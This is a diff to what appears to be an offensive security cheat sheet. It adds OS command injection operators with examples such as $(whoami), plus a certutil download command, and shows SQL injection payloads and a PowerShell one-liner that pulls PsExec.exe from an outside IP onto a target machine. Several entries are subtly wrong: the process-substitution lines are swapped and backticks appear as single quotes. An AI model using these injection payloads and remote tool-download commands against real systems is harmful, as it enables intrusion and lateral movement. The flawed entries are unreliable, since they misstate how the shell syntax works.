@@ -94,6 +94,16 @@
 `' or 1=1 --`    
 `' or 1=1 -- -`    
 
+##### OS Command Injection    
+cmd1|cmd2  : Uses of | will make command 2 to be executed weather command 1 execution is successful or not.
+cmd1;cmd2  : Uses of ; will make command 2 to be executed weather command 1 execution is successful or not.
+cmd1||cmd2  : Command 2 will only be executed if command 1 execution fails.
+cmd1&&cmd2 : Command 2 will only be executed if command 1 execution succeeds.
+$(cmd) : For example, echo $(whoami) or $(touch test.sh; echo 'ls' > test.sh)
+'cmd' : It's used to execute specific command. For example, 'whoami'
+>(cmd): <(ls)
+<(cmd): >(ls)
+
 ### * LFI Example    
 ***
 
@@ -161,8 +171,13 @@ OR
 
 OR 
 
-###### Powershell Download
+###### Powershell Download     
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.10.10.10/PsExec.exe','C:\Users\hostname\Desktop\PsExec.exe')"`
+
+OR
+
+###### Certutil Download    
+`certutil.exe -urlcache -split -f https://myserver/filename outputfilename`
 
 ##### In Linux Environment
 
